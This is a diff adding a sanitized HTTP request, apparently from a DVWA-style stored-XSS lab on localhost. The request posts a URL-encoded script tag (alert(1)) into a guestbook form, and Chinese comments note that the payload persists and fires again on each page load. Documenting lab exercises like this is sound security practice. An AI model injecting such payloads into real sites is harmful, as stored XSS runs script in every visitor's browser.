@@ -1,0 +1,9 @@
+POST /vulnerabilities/xss_s/ HTTP/1.1
+Host: 127.0.0.1:8081
+Content-Type: application/x-www-form-urlencoded
+
+txtName=test&mtxMessage=xss-test%3Cscript%3Ealert%281%29%3C%2Fscript%3E&btnSign=Sign+Guestbook
+
+# 脱敏请求示例。
+# Cookie、Referer、User-Agent 等个人环境字段已省略。
+# 留言中的 payload 已持久化，刷新页面后会再次触发。
